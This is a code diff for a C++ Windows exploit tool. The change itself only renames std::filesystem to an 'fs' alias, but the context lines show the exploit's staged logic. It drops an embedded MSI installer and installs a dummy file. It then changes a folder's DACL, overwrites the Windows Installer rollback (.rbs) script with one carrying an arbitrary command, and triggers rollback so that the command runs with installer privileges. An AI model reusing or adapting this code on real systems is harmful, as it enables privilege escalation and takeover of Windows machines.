@@ -14,6 +14,7 @@ import std;
 import offwinlib;
 
 using namespace std::string_literals;
+namespace fs = std::filesystem;
 
 static void print_usage()
 {
@@ -30,7 +31,7 @@ static void start_installer(const std::wstring& msi_path, const std::wstring& co
 
 static std::wstring extract_installer()
 {
-	auto msi_path = std::wstring{std::filesystem::temp_directory_path()} + owl::misc::generate_uuid() + L".msi";
+	auto msi_path = std::wstring{fs::temp_directory_path()} + owl::misc::generate_uuid() + L".msi";
 	std::wcout << std::format(L"[*] Extracting installer to {}...", msi_path) << std::endl;
 	auto msi_data = owl::resource::get_resource(IDR_RCDATA1);
 	std::ofstream msi_file{msi_path, std::ios::binary};
@@ -57,7 +58,7 @@ int wmain(int argc, wchar_t* argv[])
 		{
 			auto msi_path = extract_installer();
 
-			auto dummy_file_folder = std::wstring{std::filesystem::temp_directory_path()} + owl::misc::generate_uuid();
+			auto dummy_file_folder = std::wstring{fs::temp_directory_path()} + owl::misc::generate_uuid();
 			auto dummy_file_path = dummy_file_folder + LR"(\a)";
 			std::wcout << std::format(L"[*] Installing dummy file {}...", dummy_file_path) << std::endl;
 			MsiSetInternalUI(INSTALLUILEVEL_NONE, nullptr);
@@ -95,7 +96,7 @@ int wmain(int argc, wchar_t* argv[])
 
 			std::wcout << L"[*] Deleting dummy file and installer..." << std::endl;
 			dummy_file_new.reset();
-			std::filesystem::remove(msi_path);
+			fs::remove(msi_path);
 			std::wcout << L"[+] Files deleted." << std::endl;
 		}
 		else if (stage == L"2")
@@ -144,7 +145,7 @@ int wmain(int argc, wchar_t* argv[])
 			std::wcout << L"[+] DACL applied." << std::endl;
 
 			std::wcout << L"[*] Overwriting RBS file..." << std::endl;
-			auto folder_iterator = std::filesystem::directory_iterator{installer_folder_path};
+			auto folder_iterator = fs::directory_iterator{installer_folder_path};
 			auto rbs_path = std::ranges::find_if(folder_iterator, [](const auto& dir_entry) { return dir_entry.path().extension() == L".rbs"; });
 			THROW_WIN32_IF(ERROR_FILE_NOT_FOUND, rbs_path == std::ranges::cend(folder_iterator));
 			auto rbs = owl::misc::build_rbs(L"Whatever", command);
@@ -160,7 +161,7 @@ int wmain(int argc, wchar_t* argv[])
 			std::wcout << L"[+] Rollback complete." << std::endl;
 
 			std::wcout << L"[*] Deleting installer..." << std::endl;
-			std::filesystem::remove(msi_path);
+			fs::remove(msi_path);
 			std::wcout << L"[+] File deleted." << std::endl;
 		}
 	}
